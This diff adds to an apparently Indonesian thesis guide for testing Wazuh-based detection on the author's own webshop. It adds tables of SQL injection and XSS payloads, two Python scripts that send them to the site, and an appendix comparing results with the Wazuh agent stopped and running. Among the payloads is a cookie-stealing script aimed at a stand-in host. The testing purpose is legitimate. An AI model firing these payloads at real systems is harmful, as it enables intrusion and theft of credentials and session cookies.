@@ -385,6 +385,52 @@ Metrik yang dihitung: detection rate, false positive, waktu deteksi (serangan �
 5. **Varian VPN:** nyalakan VPN, buka halaman utama dengan **browser yang sama** → tetap **403** (ban perangkat). Dashboard: Device & Akun Ban menandai "IP berubah".
 6. Kontrol normal: `/api/products?search=diamond` → 200, tanpa event.
 
+**Kumpulan payload uji (lebih realistis).** Supaya pengujian tidak terkesan hanya satu payload sederhana, kirim beberapa kategori payload berikut dari IP uji ke parameter pencarian (`/api/products?search=` atau `/products?q=`). Di sistem ini semuanya tetap ditolak **400** (Prisma memisahkan data dari perintah + deteksi pola), tetapi kumpulan ini membuktikan deteksi tahan terhadap variasi dan penyamaran. Kumpulan yang sama dipakai pada perbandingan Wazuh aktif/nonaktif (Lampiran F).
+
+| Kategori | Contoh payload |
+|---|---|
+| Boolean / auth bypass | `' OR 1=1 -- -` , `admin' -- -` , `') OR ('1'='1` |
+| UNION (ekstraksi data) | `' UNION SELECT NULL,email,password FROM users -- -` |
+| Error-based | `' AND CAST((SELECT version()) AS int) -- -` |
+| Blind boolean | `' AND 1=1 -- -` vs `' AND 1=2 -- -` (kalau hasilnya beda = rentan) |
+| Blind time-based | `' AND 1=(SELECT 1 FROM pg_sleep(5)) -- -` (kalau ada jeda 5 dtk = rentan) |
+| Stacked query | `'; SELECT pg_sleep(5) -- -` |
+| Penyamaran | huruf campur `' UnIoN SeLeCt 1 -- -` ; komentar sisip `'/**/OR/**/1=1 -- -` ; URL-encode ganda `%2527%2520OR%25201%253D1` |
+
+Jalankan seluruh daftar sekaligus dengan skrip kecil ini dari terminal Kali:
+
+```python
+# uji-sqli.py — kirim daftar payload ke aplikasi sendiri (pengujian skripsi).
+import urllib.parse, urllib.request, urllib.error, time
+BASE = "https://saladinshop.duckdns.org/api/products"
+payloads = [
+    "' OR 1=1 -- -",
+    "admin' -- -",
+    "') OR ('1'='1",
+    "' UNION SELECT NULL,email,password FROM users -- -",
+    "' AND CAST((SELECT version()) AS int) -- -",
+    "' AND 1=1 -- -",
+    "' AND 1=2 -- -",
+    "' AND 1=(SELECT 1 FROM pg_sleep(5)) -- -",
+    "'; SELECT pg_sleep(5) -- -",
+    "' UnIoN SeLeCt 1 -- -",
+    "'/**/OR/**/1=1 -- -",
+]
+for p in payloads:
+    url = BASE + "?search=" + urllib.parse.quote(p)
+    t0 = time.time()
+    try:
+        code = urllib.request.urlopen(url, timeout=15).status
+    except urllib.error.HTTPError as e:
+        code = e.code
+    except Exception as e:
+        code = type(e).__name__
+    print(f"{code}\t{round(time.time()-t0,2)}s\t{p}")
+    time.sleep(1)
+```
+
+Dengan Wazuh **aktif**, payload pertama sudah memicu rule 110100 dan blokir IP, sehingga payload berikutnya dijawab **403** oleh Nginx — ini justru bukti pengurungan bekerja. Dengan Wazuh **nonaktif**, seluruh daftar dijawab **400** tanpa blokir, dan uji *time-based* tidak menimbulkan jeda (bukti tidak rentan).
+
 **Bukti identitas: mengapa VPN di browser yang sama tetap terblokir, tetapi browser lain lolos.**
 
 Lakukan **Prosedur Bukti Identitas (Lampiran D)** segera setelah penyerang terblokir. Hasil yang diharapkan:
@@ -941,6 +987,47 @@ Untuk 10 percobaan, pakai beberapa akun uji bergantian atau tunggu 15 menit agar
 
 Kontrol normal: `/products?q=minecraft` → 200, tanpa event.
 
+**Kumpulan payload uji (lebih realistis).** Kirim beberapa kategori payload XSS berikut ke `/products?q=` dari IP uji. Di sistem ini semuanya ditolak **400** oleh deteksi pola, dan andai lolos pun React tetap menyandikannya sebagai teks, tetapi kumpulan ini membuktikan deteksi tahan terhadap variasi. Kumpulan yang sama dipakai pada perbandingan Wazuh aktif/nonaktif (Lampiran F).
+
+| Kategori | Contoh payload |
+|---|---|
+| Script klasik | `<script>alert(document.domain)</script>` |
+| Atribut / event | `"><img src=x onerror=alert(1)>` , `"><svg/onload=alert(1)>` |
+| Tanpa tag script | `<body onload=alert(1)>` , `<input autofocus onfocus=alert(1)>` |
+| URI javascript | `<a href="javascript:alert(1)">klik</a>` |
+| Uji HttpOnly (curi cookie) | `<script>new Image().src='//penampung-uji/?c='+document.cookie</script>` |
+| Penyamaran | URL-encode `%3Cscript%3Ealert(1)%3C/script%3E` ; encode ganda `%253Cscript%253E` ; sisip `<scr<script>ipt>alert(1)</script>` ; huruf campur `<ScRiPt>alert(1)</ScRiPt>` |
+
+Payload "curi cookie" dipakai untuk membuktikan mitigasi: seandainya skrip berjalan sekalipun, cookie `sv_did` dan cookie sesi berstatus `HttpOnly`, sehingga `document.cookie` tidak memuatnya dan tidak ada yang dapat dicuri. Alamat `//penampung-uji/` hanya contoh dan tidak pernah benar-benar dihubungi karena permintaan sudah ditolak 400.
+
+Skrip kecil untuk mengirim seluruh daftar:
+
+```python
+# uji-xss.py — kirim daftar payload XSS ke aplikasi sendiri (pengujian skripsi).
+import urllib.parse, urllib.request, urllib.error, time
+BASE = "https://saladinshop.duckdns.org/products"
+payloads = [
+    "<script>alert(document.domain)</script>",
+    '"><img src=x onerror=alert(1)>',
+    '"><svg/onload=alert(1)>',
+    "<body onload=alert(1)>",
+    "<input autofocus onfocus=alert(1)>",
+    '<a href="javascript:alert(1)">klik</a>',
+    "<scr<script>ipt>alert(1)</script>",
+    "<ScRiPt>alert(1)</ScRiPt>",
+]
+for p in payloads:
+    url = BASE + "?q=" + urllib.parse.quote(p)
+    try:
+        code = urllib.request.urlopen(url, timeout=15).status
+    except urllib.error.HTTPError as e:
+        code = e.code
+    except Exception as e:
+        code = type(e).__name__
+    print(f"{code}\t{p}")
+    time.sleep(1)
+```
+
 **Bukti identitas: mengapa VPN di browser yang sama tetap terblokir, tetapi browser lain lolos.**
 
 Lakukan **Prosedur Bukti Identitas (Lampiran D)** setelah IP penguji terblokir. Hasil yang diharapkan:
@@ -1305,3 +1392,60 @@ Rujukan di bawah sudah dibaca dari dokumen aslinya (PDF PCI DSS v4.0.1 pada 22 N
 **Contoh entri daftar pustaka** (sesuaikan dengan format institusi Anda, lengkapi dari halaman sampul dokumen):
 - PCI Security Standards Council. (2024). *Payment Card Industry Data Security Standard: Requirements and Testing Procedures, Version 4.0.1.* PCI Security Standards Council.
 - National Institute of Standards and Technology. (tahun terbit dari halaman sampul). *NIST Special Publication 800-63B-4: Digital Identity Guidelines, Authentication and Authenticator Management.* Diakses 22 November 2026 dari https://pages.nist.gov/800-63-4/sp800-63b.html (lengkapi nama penulis dari halaman sampul).
+
+---
+
+## Lampiran F — Perbandingan Wazuh aktif dan nonaktif
+
+**Tujuan.** Menunjukkan apa yang berubah ketika Wazuh dimatikan. Yang dibandingkan adalah peran Wazuh (deteksi, blokir otomatis, notifikasi, jejak audit), **bukan** pencegahan — pencegahan tetap dilakukan aplikasi di kedua kondisi. Serangan perwakilan: SQL injection (S01) dan XSS (S08) memakai `uji-sqli.py` dan `uji-xss.py`, ditambah alur belanja normal.
+
+**Penting.** Mematikan Wazuh menonaktifkan pemantauan untuk sementara. Lakukan hanya dalam jendela uji yang terkontrol di lab, lalu **nyalakan kembali segera setelah selesai** (langkah terakhir).
+
+### F.1 Kondisi NONAKTIF (Wazuh mati)
+
+1. Di **EC2 App**, hentikan agent supaya tidak ada kejadian yang dikirim ke manager:
+
+   ```bash
+   sudo systemctl stop wazuh-agent
+   ```
+
+   (Opsional, untuk benar-benar mati total, di **EC2 Wazuh**: `sudo systemctl stop wazuh-manager`.)
+2. Pastikan IP uji **tidak** sedang diblokir dari percobaan sebelumnya (tunggu timeout atau buka blokir dari dasbor).
+3. Dari **IP uji**, jalankan `python3 uji-sqli.py` lalu `python3 uji-xss.py`.
+4. Jalankan **alur belanja normal**: katalog → login → checkout dengan voucher sah → bayar Sandbox → terima produk.
+5. Amati dan catat:
+   - Respons aplikasi tetap **400** untuk semua payload (aplikasi tetap menolak; data tidak bocor; uji *time-based* tanpa jeda).
+   - Blokir **tidak ada**: muat ulang halaman toko dari IP uji → tetap **200** (situs tetap terbuka, penyerang bebas mengulang).
+   - **Tidak ada** pesan Telegram.
+   - **Tidak ada** alert baru di Wazuh Dashboard maupun dasbor administrator.
+   - Alur normal berhasil penuh tanpa alert maupun blokir.
+
+### F.2 Kondisi AKTIF (Wazuh nyala)
+
+1. Nyalakan kembali:
+
+   ```bash
+   sudo systemctl start wazuh-agent     # di EC2 App
+   # jika tadi dihentikan: sudo systemctl start wazuh-manager   (di EC2 Wazuh)
+   ```
+
+   Pastikan agent kembali **Active** (Wazuh Dashboard atau `sudo /var/ossec/bin/agent_control -l` di manager).
+2. Pastikan IP uji belum diblokir, lalu ulangi langkah 3–4 di atas.
+3. Amati dan catat:
+   - Payload pertama tetap **400**, lalu rule sasaran terbit dalam hitungan detik (110100 untuk SQLi, 110800 untuk XSS).
+   - Active Response menulis `deny <IP>` → permintaan berikutnya dari IP uji dijawab **403** oleh Nginx (situs terkunci).
+   - **Telegram terkirim**; alert tampil di dasbor; riwayat blokir terisi.
+   - Alur normal tetap berhasil penuh tanpa alert maupun blokir (tidak ada *false positive*).
+
+### F.3 Ringkasan
+
+| Aspek | Wazuh nonaktif | Wazuh aktif |
+|---|---|---|
+| Serangan ditolak aplikasi | Ya (400) | Ya (400) |
+| Data bocor / serangan tembus | Tidak | Tidak |
+| Terdeteksi dan tercatat | Tidak | Ya |
+| IP diblokir otomatis | Tidak (situs tetap terbuka) | Ya (403, 30 menit) |
+| Telegram | Tidak | Ya |
+| Alur belanja normal | Berhasil, tanpa alert | Berhasil, tanpa alert |
+
+Tangkapan layar tiap kondisi dipakai sebagai bukti pada Subbab 4.8 naskah.
